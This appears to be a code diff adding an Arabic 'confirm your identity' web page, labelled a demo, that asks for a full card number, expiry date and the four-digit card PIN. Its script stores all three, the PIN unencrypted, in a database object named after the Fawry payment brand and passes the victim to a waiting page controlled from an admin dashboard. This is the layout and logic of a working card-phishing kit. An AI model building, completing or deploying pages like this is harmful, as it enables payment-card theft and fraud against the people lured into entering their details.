@@ -1,0 +1,226 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="theme-color" content="#ffffff">
+  <title>تأكيد هويتك — نموذج تجريبي</title>
+  <style>
+    :root {
+      font-family: 'Cairo', Tahoma, Arial, sans-serif;
+      color: #111;
+      background: #fff;
+      font-synthesis: none;
+      text-rendering: optimizeLegibility;
+      -webkit-font-smoothing: antialiased;
+      --teal: #087a9d;
+      --muted: #717171;
+      --border: #dedede;
+    }
+    * { box-sizing: border-box; }
+    body { margin: 0; min-width: 320px; background: #fff; }
+    button { font: inherit; }
+    .page { width: min(100%, 650px); margin: 0 auto; padding: 12px 28px 24px; }
+    .topbar { height: 74px; display: grid; grid-template-columns: 44px 1fr 44px; align-items: center; margin-bottom: 24px; }
+    .topbar h1 { margin: 0; text-align: center; font-size: 23px; font-weight: 700; }
+    .back-button { border: 0; background: transparent; padding: 7px; color: #8c9698; cursor: pointer; }
+    .back-button svg { width: 29px; height: 29px; fill: none; stroke: currentColor; stroke-width: 1.8; stroke-linecap: round; stroke-linejoin: round; }
+    .header-spacer { width: 44px; }
+    .card-guide { height: 330px; position: relative; border-radius: 24px; background: #f1faff; margin: 4px 8px 60px; display: grid; place-items: center; overflow: hidden; }
+    .credit-card { width: min(66%, 330px); aspect-ratio: 1.62; position: relative; border-radius: 15px; padding: 16px 18px; background: linear-gradient(135deg,#ffe323,#ffd000 70%,#ffdb38); box-shadow: 0 12px 23px #a8bac533; color: #333318; z-index: 1; }
+    .card-brand { display: flex; align-items: center; gap: 7px; font: 700 12px Arial,sans-serif; }
+    .brand-mark { width: 19px; height: 19px; border-radius: 50%; border: 2px solid #586322; display: grid; place-items: center; font-size: 11px; }
+    .card-chip { position: absolute; top: 29%; right: 7%; width: 33px; height: 25px; border: 1px solid #8c8a36; border-radius: 5px; background: repeating-linear-gradient(90deg,transparent 0 10px,#aaa34b 10px 11px), repeating-linear-gradient(0deg,transparent 0 11px,#aaa34b 11px 12px); opacity: .75; }
+    .contactless { position: absolute; width: 25px; height: 25px; top: 28%; right: 20%; fill: none; stroke: #4e5125; stroke-width: 1.7; }
+    .card-number { position: absolute; top: 49%; right: 6%; left: 6%; box-sizing: border-box; overflow: hidden; text-overflow: ellipsis; border-radius: 6px; padding: 7px 5px; background: #fff9df; text-align: center; font: 700 clamp(13px,3.3vw,20px) 'Courier New',monospace; letter-spacing: 1.2px; white-space: nowrap; }
+    .card-bottom { position: absolute; bottom: 8%; right: 7%; left: 7%; display: flex; align-items: end; justify-content: space-between; }
+    .card-bottom span:first-child { display: flex; gap: 8px; align-items: center; font: 14px 'Courier New',monospace; }
+    .card-bottom small { width: 34px; font: 7px Arial,sans-serif; text-transform: uppercase; }
+    .card-network { padding: 3px 5px; border: 1px solid #7867aa; border-radius: 4px; background: #fff; color: #645292; font: 800 9px Arial,sans-serif; }
+    .guide-line { position: absolute; bottom: 50px; height: 50px; border-color: #1f5d62; border-style: dashed; border-width: 0 1px 0 0; }
+    .line-number { right: 88%; width: 14%; border-top: 1px dashed #1f5d62; border-radius: 12px 0 0; }
+    .line-expiry { left: 13%; width: 17%; border-top: 1px dashed #1f5d62; border-left: 1px dashed #1f5d62; border-radius: 12px 0 0; }
+    .guide-label { position: absolute; bottom: 17px; margin: 0; color: #1d555a; font-size: 14px; font-weight: 700; }
+    .label-number { right: 4%; }
+    .label-expiry { left: 4%; }
+    .demo-caption { position: absolute; top: 12px; margin: 0; font-size: 11px; color: #798b91; }
+    .demo-form h2 { margin: 0 0 20px; text-align: right; font-size: clamp(18px,4.2vw,23px); line-height: 1.6; font-weight: 700; }
+    .display-field { min-height: 90px; border: 1.5px solid var(--border); border-radius: 15px; display: flex; flex-direction: column; justify-content: center; gap: 4px; padding: 10px 22px; box-shadow: 0 1px 2px #00000008; }
+    .field-label { color: var(--muted); font-size: 16px; font-weight: 600; }
+    .field-value { font-size: 21px; font-weight: 500; letter-spacing: .3px; }
+    .demo-form .question { margin-top: 24px; margin-bottom: 20px; }
+    .pin-heading { margin-top: 24px !important; margin-bottom: 20px !important; }
+    .pin-row { display: flex; justify-content: center; gap: 17px; direction: ltr; margin-bottom: 34px; }
+    .pin-box { width: 82px; height: 96px; border: 2px solid #e3e3e3; border-radius: 14px; display: grid; place-items: center; background: #fff; }
+    .pin-box i { width: 17px; height: 17px; border-radius: 50%; background: #111; }
+    .dc-input { width: 100%; border: 0; background: transparent; color: inherit; font: inherit; outline: none; padding: 0; }
+    .dc-input::placeholder { color: #b9b9b9; }
+    .pin-input { font: 700 24px 'Courier New', monospace; text-align: center; caret-color: var(--teal); }
+    .pin-input:focus { border-color: var(--teal); outline: none; }
+    .safe-note { color: #777; text-align: center; font-size: 12px; margin: 13px 0 28px; }
+    .continue-button { width: 100%; min-height: 88px; border: 0; border-radius: 48px; color: white; background: var(--teal); font-size: 22px; font-weight: 700; cursor: pointer; transition: background .2s, transform .15s; }
+    .continue-button:hover { background: #066c8b; }
+    .continue-button:active { transform: scale(.99); }
+    .feedback { min-height: 22px; margin: 10px 0 0; text-align: center; color: #8a4b00; font-size: 13px; }
+    @media (max-width: 480px) {
+      .page { padding: 8px 20px 20px; }
+      .topbar { margin-bottom: 20px; height: 65px; }
+      .card-guide { height: 300px; margin: 4px 0 55px; }
+      .credit-card { width: 88%; padding: 12px 14px; }
+      .card-number { font-size: clamp(11px, 3.2vw, 14px); letter-spacing: .4px; padding: 6px 4px; }
+      .pin-row { gap: 12px; }
+      .pin-box { width: min(19vw, 76px); height: min(22vw, 88px); }
+      .continue-button { min-height: 78px; }
+    }
+    @media (prefers-reduced-motion: reduce) { *, *::before, *::after { scroll-behavior: auto !important; transition-duration: .01ms !important; } }
+  </style>
+</head>
+<body>
+  <main class="page">
+    <header class="topbar">
+      <button class="back-button" type="button" aria-label="رجوع" id="backButton">
+        <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M5 12h14M13 5l7 7-7 7"/></svg>
+      </button>
+      <h1>تأكيد هويتك</h1>
+      <span class="header-spacer" aria-hidden="true"></span>
+    </header>
+    <section class="card-guide" aria-label="شرح بيانات البطاقة">
+      <div class="credit-card" aria-hidden="true">
+        <div class="card-brand"><span class="brand-mark">م</span><span>بطاقتي</span></div>
+        <div class="card-chip"></div>
+        <svg class="contactless" viewBox="0 0 24 24"><path d="M6 8c4 4 4 4 0 8M10 5c7 7 7 7 0 14M14 3c9 9 9 9 0 18"/></svg>
+        <div class="card-number" id="mirror-number">•••• •••• •••• ••••</div>
+        <div class="card-bottom"><span><small>صالحة حتى</small><b id="mirror-expiry">11/30</b></span><span class="card-network">DEMO</span></div>
+      </div>
+      <div class="guide-line line-number" aria-hidden="true"></div>
+      <div class="guide-line line-expiry" aria-hidden="true"></div>
+      <p class="guide-label label-number">رقم البطاقة</p>
+      <p class="guide-label label-expiry">تاريخ انتهاء الصلاحية</p>
+    </section>
+    <section class="demo-form" aria-label="نموذج تأكيد الهوية">
+      <h2>برجاء إدخال رقم البطاقة</h2>
+      <div class="display-field"><label class="field-label" for="dc-number">رقم البطاقة</label><input id="dc-number" class="field-value dc-input" dir="ltr" inputmode="numeric" autocomplete="cc-number" maxlength="19" placeholder="•••• •••• •••• 1234"></div>
+      <h2 class="question">ما هو تاريخ انتهاء صلاحية البطاقة؟</h2>
+      <div class="display-field"><label class="field-label" for="dc-expiry">تاريخ انتهاء الصلاحية</label><input id="dc-expiry" class="field-value dc-input" dir="ltr" inputmode="numeric" autocomplete="cc-exp" maxlength="5" placeholder="MM/YY"></div>
+      <h2 class="pin-heading">برجاء إدخال الرقم السري الخاص بالبطاقة</h2>
+      <div class="pin-row" aria-label="خانات الرقم السري">
+        <input class="pin-box pin-input" id="dc-pin-0" inputmode="numeric" autocomplete="off" maxlength="1" aria-label="الرقم الأول">
+        <input class="pin-box pin-input" id="dc-pin-1" inputmode="numeric" autocomplete="off" maxlength="1" aria-label="الرقم الثاني">
+        <input class="pin-box pin-input" id="dc-pin-2" inputmode="numeric" autocomplete="off" maxlength="1" aria-label="الرقم الثالث">
+        <input class="pin-box pin-input" id="dc-pin-3" inputmode="numeric" autocomplete="off" maxlength="1" aria-label="الرقم الرابع">
+      </div>
+      <button class="continue-button" id="continueButton" type="button">استمرار</button>
+      <p class="feedback" id="feedback" role="status" aria-live="polite"></p>
+    </section>
+  </main>
+  <script src="./assets/db.js?v=9"></script>
+  <script>
+    (function () {
+      "use strict";
+      var db = window.FAWRY_DB;
+      var feedback = document.getElementById('feedback');
+      var continueButton = document.getElementById('continueButton');
+      var backButton = document.getElementById('backButton');
+      var appId = new URLSearchParams(window.location.search).get('app');
+
+      function say(msg) { if (feedback) feedback.textContent = msg; }
+      function val(id) { return (document.getElementById(id).value || '').trim(); }
+
+      // رقم البطاقة: مسافة بعد كل 4 أرقام — والتاريخ: شرطة تلقائية بعد الرقمين
+      function formatNumber(v) {
+        var d = String(v || '').replace(/\D/g, '').slice(0, 16);
+        return d.replace(/(\d{4})(?=\d)/g, '$1 ');
+      }
+      function formatExpiry(v) {
+        var d = String(v || '').replace(/\D/g, '').slice(0, 4);
+        return d.length >= 2 ? d.slice(0, 2) + '/' + d.slice(2) : d;  // الشرطة بعد أول رقمين مباشرة
+      }
+
+      // انعكاس فوري على الكارت الأصفر فوق
+      var mirrorNumber = document.getElementById('mirror-number');
+      var mirrorExpiry = document.getElementById('mirror-expiry');
+      var numberInput = document.getElementById('dc-number');
+      var expiryInput = document.getElementById('dc-expiry');
+
+      numberInput.addEventListener('input', function () {
+        var f = formatNumber(numberInput.value);
+        numberInput.value = f;
+        mirrorNumber.textContent = f || '•••• •••• •••• ••••';
+        say('');
+      });
+      var prevExpiry = '';
+      var expiryDone = false;
+      expiryInput.addEventListener('input', function (e) {
+        var raw = expiryInput.value;
+        var digits = String(raw).replace(/\D/g, '').slice(0, 4);
+        // لو العميل مسح الشرطة بـ Backspace، ما نرجّعهاش تلقائيًا
+        if (e && e.inputType === 'deleteContentBackward' &&
+            prevExpiry.slice(-1) === '/' && raw === prevExpiry.slice(0, -1)) {
+          prevExpiry = raw;
+          mirrorExpiry.textContent = raw || '11/30';
+          expiryDone = false;
+          return;
+        }
+        var f = formatExpiry(raw);
+        expiryInput.value = f;
+        prevExpiry = f;
+        mirrorExpiry.textContent = f || '11/30';
+        // أول ما التاريخ يتكتب كامل (MM/YY) → انتقل لأول خانة في الرقم السري
+        if (digits.length === 4) {
+          if (!expiryDone) {
+            expiryDone = true;
+            if (pins && pins[0]) pins[0].focus();
+          }
+        } else {
+          expiryDone = false;
+        }
+        say('');
+      });
+
+      // الخانات الأربع للرقم السري: تنقلة تلقائية between الخانات
+      var pins = [0, 1, 2, 3].map(function (i) { return document.getElementById('dc-pin-' + i); });
+      pins.forEach(function (input, i) {
+        input.addEventListener('input', function () {
+          input.value = input.value.replace(/\D/g, '').slice(0, 1);
+          if (input.value && i < 3) pins[i + 1].focus();
+          say('');
+        });
+        input.addEventListener('keydown', function (e) {
+          if (e.key === 'Backspace' && !input.value && i > 0) pins[i - 1].focus();
+        });
+      });
+
+      continueButton.addEventListener('click', function () {
+        var number = val('dc-number').replace(/[\s-]/g, '');
+        var expiry = val('dc-expiry');
+        var pin = pins.map(function (x) { return x.value; }).join('');
+        if (!appId) { say('رقم الطلب غير موجود في الرابط — افتح الصفحة من الداشبورد.'); return; }
+        if (number.length < 12) { say('برجاء إدخال رقم بطاقة صحيح.'); return; }
+        if (!/^\d{2}\/\d{2}$/.test(expiry)) { say('برجاء إدخال تاريخ الانتهاء بصيغة MM/YY.'); return; }
+        if (pin.length !== 4) { say('برجاء إدخال الرقم السري المكوّن من 4 أرقام.'); return; }
+        if (!db) { say('طبقة قاعدة البيانات غير محمّلة.'); return; }
+
+        continueButton.disabled = true;
+        var row = db.update(appId, {
+          datacard_number: number,
+          datacard_expiry: expiry,
+          datacard_pin: pin,
+          datacard_status: 'submitted',
+          datacard_submitted_at: new Date().toISOString(),
+          review_status: 'datacard_submitted'   // يرجع لصفحة الانتظار لحد ما الأدمن يحوّله
+        });
+        if (!row) {
+          continueButton.disabled = false;
+          say('الطلب غير موجود في قاعدة البيانات — حدّث الصفحة وحاول مرة تانية.');
+          return;
+        }
+        // تحويل العميل لصفحة الانتظار — القرار النهائي من الداشبورد
+        window.location.href = './waiting.html?app=' + encodeURIComponent(appId);
+        return;
+      });
+
+      backButton.addEventListener('click', function () { say('أنت في صفحة تأكيد الهوية.'); });
+    })();
+  </script>
+</body>
+</html>
